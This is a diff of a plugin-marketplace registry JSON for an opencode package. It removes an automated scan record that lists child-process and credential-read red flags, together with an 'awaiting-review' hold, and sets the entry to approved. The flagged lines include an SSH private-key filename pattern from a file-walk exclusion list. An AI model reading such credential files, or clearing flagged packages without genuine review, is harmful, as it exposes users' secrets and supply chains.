-            "child-process:package/lib/harness-parity.ts — L29: import { execFileSync } from \"child_process\";",
-            "child-process:package/opencode/plugin.ts — L52: import { spawnSync } from \"node:child_process\";",
-            "literal-ip:package/lib/pr-merge-poll.ts — L36: …`fetch-error:` carries — the fence's `gh_err_line` cut, `${e:0:200}`. */",
-            "child-process:package/skills/frontend-anti-slop/scripts/tier1-scan.ts — L48: // Use Bun.spawnSync (no shell expansion, argv-array form — no command-injection"
-          ],
-          "redFlags": [
-            "credential-read:package/skills/pencil-setup/scripts/check_deps.sh — L29: # pen-cli/package-lock.json and pen-cli/.npmrc move together for regeneration; bumping it requires a green engine-contract-pro…",
-            "credential-read:package/skills/pencil-setup/scripts/copy_adapter.sh — L141: # ~/.ssh/authorized_keys. `rm -f` unlinks the symlink itself; the",
-            "credential-read:package/skills/pencil-setup/scripts/engine-contract-probe.sh — L911: copyFileSync(join(penCliDir, \".npmrc\"), join(ci, \".npmrc\"));",
-            "credential-read:package/skills/kb-search/scripts/hydrate-kb-semantic-deps.sh — L129: for src_name in package.json package-lock.json .npmrc; do",
-            "credential-read:package/skills/registry-breakglass-mirror/scripts/mirror-ghcr-to-zot.sh — L849: # Push phase: private keychain; the sink is plain HTTP on the private net.",
-            "credential-read:package/skills/launch-check/scripts/lib/safe-walk.sh — L45: id_rsa*|*/id_rsa*|id_dsa*|*/id_dsa*|id_ecdsa*|*/id_ecdsa*|id_ed25519*|*/id_ed25519*) r…",
-            "credential-read:package/skills/operator-bootstrap/template.sh — L329: #   (umask 022; printf '%s\\n' \"$pubkey\" > \"$HOME/.ssh/id.pub\")",
-            "credential-read:package/skills/git-worktree/scripts/worktree-manager.sh — L1711: # project .npmrc — memoize so N npm-lock app dirs cost one ~1s spawn, not N."
-          ],
-          "pluginModule": true,
-          "skillPayload": true
-        },
-        "verification": {
-          "status": "verified",
-          "level": "structure",
-          "opencodeVersion": "2.4.6",
-          "verifiedAt": "2026-12-08T20:14:03.841Z",
-          "runUrl": "https://github.com/awesome-market/awesome-opencode-market/actions/runs/48151136296/job/147778627363",
-          "integrity": "sha512-fJHn3d6SaFxmSUNqSzs9ei5mkDzkY1Z2xvuwJLn4mrkdyzouQKIBLowksCDURIDjZZ1J7U/Rr/R9UU+crhSZCw==",
-          "harnessGen": 6
-        },
-        "features": [],
-        "compat": {},
-        "contains": [
-          "skill"
-        ],
-        "integrity": "sha512-fJHn3d6SaFxmSUNqSzs9ei5mkDzkY1Z2xvuwJLn4mrkdyzouQKIBLowksCDURIDjZZ1J7U/Rr/R9UU+crhSZCw==",
-        "publishedAt": "2026-12-08T19:14:08.069Z",
-        "reason": "awaiting-review",
-        "heldAt": "2026-12-08T19:43:38.527Z"
-      }
+      "approval": "approved"
     },
     {
       "name": "JimLiu/baocut",
